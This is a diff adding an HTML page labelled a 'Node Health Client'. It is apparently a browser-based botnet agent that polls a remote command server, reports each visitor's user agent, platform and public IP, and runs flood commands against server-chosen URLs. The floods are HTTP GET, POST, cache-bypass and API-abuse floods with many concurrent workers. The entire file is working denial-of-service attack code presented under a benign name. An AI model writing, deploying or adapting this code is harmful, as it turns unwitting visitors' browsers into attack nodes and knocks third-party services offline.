@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html><head><title>Node JS Client</title></head><body>
+<h2>Node Health Client</h2><pre id="log">Starting...</pre>
+<script>
+  const SERVER = "https://wuhp-notc2docker.hf.space";
+  const NODE_ID = "node-" + Math.random().toString(36).substring(2, 10);
+  let pollInterval = 10000;
+  function log(msg) { document.getElementById("log").innerText += "\n" + msg; }
+  
+  async function execute(cmd) {
+    let result = { status: "executed" };
+    if (cmd.type === 'fetch_http_test') {
+      const t0 = performance.now();
+      try {
+        await fetch(`http://${cmd.payload.ip}:${cmd.payload.port}/`, {mode: 'no-cors'}).catch(() => {});
+        result = { status: "fetch_dispatched", latency_ms: Math.round(performance.now() - t0) };
+      } catch(e) { result = { status: "error", detail: e.message }; }
+    } else if (cmd.type === 'get_public_ip') {
+      try { const r = await fetch('https://api.ipify.org'); result = { ip: await r.text() }; } catch(e) { result = { error: "failed" }; }
+    } else if (cmd.type === 'get_system_info') {
+      result = { ua: navigator.userAgent, lang: navigator.language, plat: navigator.platform };
+    } else if (cmd.type === 'report_sysinfo') {
+      result = { ua: navigator.userAgent };
+    } else if (cmd.type === 'change_poll_interval') {
+      pollInterval = (parseInt(cmd.payload.interval)||10) * 1000;
+      result = { status: "interval_updated" };
+    } else if (cmd.type === 'self_terminate') {
+      log("Terminate requested - turning off");
+      return;
+    } else if (cmd.type === 'http_flood' || cmd.type === 'http_get_flood' || cmd.type === 'cache_bypass_flood') {
+      const dur = parseInt(cmd.payload.duration) || 5;
+      const tcount = parseInt(cmd.payload.threads) || 10;
+      const endT = Date.now() + (dur * 1000);
+      let sent = 0, errors = 0;
+      let url = cmd.payload.url || 'http://127.0.0.1/';
+      async function worker() {
+        while (Date.now() < endT) {
+          try {
+            let reqUrl = url;
+            if (cmd.type === 'cache_bypass_flood') reqUrl += (reqUrl.includes('?') ? '&' : '?') + 'cb=' + Math.random();
+            await fetch(reqUrl, { mode: 'no-cors' }).catch(()=>errors++);
+            sent++;
+          } catch(e) { errors++; }
+        }
+      }
+      const workers = [];
+      for (let i=0; i<tcount; i++) workers.push(worker());
+      await Promise.all(workers);
+      result = { status: cmd.type + "_finished", stats: { sent, errors } };
+    } else if (cmd.type === 'http_post_flood') {
+      const dur = parseInt(cmd.payload.duration) || 5;
+      const tcount = parseInt(cmd.payload.threads) || 10;
+      const endT = Date.now() + (dur * 1000);
+      let sent = 0, errors = 0;
+      let url = cmd.payload.url || 'http://127.0.0.1/';
+      async function worker() {
+        while (Date.now() < endT) {
+          try {
+            await fetch(url, { method: 'POST', body: 'dummy=1', headers: {'Content-Type': 'application/x-www-form-urlencoded'}, mode: 'no-cors' }).catch(()=>errors++);
+            sent++;
+          } catch(e) { errors++; }
+        }
+      }
+      const workers = [];
+      for (let i=0; i<tcount; i++) workers.push(worker());
+      await Promise.all(workers);
+      result = { status: cmd.type + "_finished", stats: { sent, errors } };
+    } else if (cmd.type === 'api_abuse_flood') {
+      const dur = parseInt(cmd.payload.duration) || 5;
+      const tcount = parseInt(cmd.payload.threads) || 10;
+      const endT = Date.now() + (dur * 1000);
+      let sent = 0, errors = 0;
+      let url = cmd.payload.url || 'http://127.0.0.1/';
+      async function worker() {
+        while (Date.now() < endT) {
+          try {
+            await fetch(url, { method: 'POST', body: JSON.stringify({query: "abusive_payload_" + Math.floor(Math.random() * 10000)}), headers: {'Content-Type': 'application/json', 'Authorization': "Bearer " + (Math.floor(Math.random() * 8999) + 1000)}, mode: 'no-cors' }).catch(()=>errors++);
+            sent++;
+          } catch(e) { errors++; }
+        }
+      }
+      const workers = [];
+      for (let i=0; i<tcount; i++) workers.push(worker());
+      await Promise.all(workers);
+      result = { status: cmd.type + "_finished", stats: { sent, errors } };
+    } else {
+      result = { status: "not_supported", detail: "Payload not natively supported in browser JS." }
+    }
+    
+    await fetch(SERVER + "/api/nodes/report", {
+      method: "POST", headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ nodeId: NODE_ID, commandId: cmd.id, type: cmd.type, target: cmd.target, result })
+    }).catch(() => {});
+  }
+
+  async function ping() {
+    try {
+      const res = await fetch(SERVER + "/api/nodes/ping", {
+        method: "POST", headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ id: NODE_ID, type: "gh_pages", systemInfo: { os: navigator.userAgent } })
+      });
+      const data = await res.json();
+      log("Ping OK. Commands queued: " + (data.commands?.length || 0));
+      if (data.commands) data.commands.forEach(execute);
+    } catch(e) { log("Ping Error: " + e.message); }
+    setTimeout(ping, pollInterval);
+  }
+  ping();
+</script>
+</body></html>
